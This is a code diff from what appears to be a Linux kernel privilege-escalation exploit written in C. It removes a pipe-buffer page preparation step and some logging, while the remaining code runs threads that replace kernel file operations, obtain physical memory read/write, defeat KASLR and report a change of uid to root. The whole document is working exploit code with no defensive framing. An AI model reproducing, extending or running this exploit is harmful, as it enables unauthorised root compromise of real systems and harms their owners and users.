@@ -10,8 +10,6 @@
  * waiter (the QEMU TCG panic class is gone by construction).
  */
 
-atomic_int pipe_prepare_request;
-atomic_int pipe_prepare_done;
 atomic_int fake_fops_request;
 atomic_int fake_fops_done;
 int memfd_leak;
@@ -76,8 +74,6 @@ int doreplacefops(void) {
 }
 
 void reset_main_route_state(void) {
-  atomic_store(&pipe_prepare_request, 0);
-  atomic_store(&pipe_prepare_done, 0);
   atomic_store(&cfi_stage_done, 0);
   cfi_last_step = 0;
   cfi_last_errno = 0;
@@ -108,11 +104,6 @@ void run_main_route_threads(void) {
   SYSCHK(pthread_create(&cfi, NULL, cfi_thread, NULL));
 
   while (!atomic_load(&cfi_stage_done) && !atomic_load(&exploit_abort)) {
-    if (atomic_exchange(&pipe_prepare_request, 0)) {
-      pr_info("prepare_pipe_buffer_page\n");
-      pipebuf_page_base = prepare_pipe_buffer_page();
-      atomic_store(&pipe_prepare_done, 1);
-    }
     if (atomic_exchange(&fake_fops_request, 0)) {
       page_base = prepare_good_kernel_page(PAGE_PAYLOAD_exp64);
       reset_main_route_state();
@@ -256,18 +247,9 @@ int run_exploit(int argc, char **argv) {
   pr_success("pipe-physrw-summary pid=%d done=%d root=%d kaslr=%d base=%016zx slide=%016zx\n",
              getpid(), atomic_load(&cfi_stage_done), root_child_done,
              kaslr_done, kaslr_base, kaslr_slide);
-  pr_success("pipe physrw pid=%d done=%d root=%d kaslr=%d read_ok=%d "
-             "write_ok=%d rw64=%d/%d uid=%u->%u\n",
+  pr_success("pipe physrw pid=%d done=%d root=%d kaslr=%d uid=%u->%u\n",
              getpid(), atomic_load(&cfi_stage_done), root_child_done, kaslr_done,
-             physrw_read_ok, physrw_write_ok, physrw_read64_ok, physrw_write64_ok,
              root_uid_before, root_uid_after);
-  if (pipe_prepare_child > 0) {
-    /* Best-effort reap: the child may already be gone (ESRCH) or reaped by
-     * its own path, and SYSCHK here would abort a successful attempt. */
-    kill(pipe_prepare_child, SIGKILL);
-    while (waitpid(pipe_prepare_child, NULL, 0) < 0 && errno == EINTR) {
-    }
-  }
   int exploit_ok = atomic_load(&cfi_stage_done) && root_child_done;
   if (exploit_ok) {
     pid_t keeper = spawn_allocation_keeper();
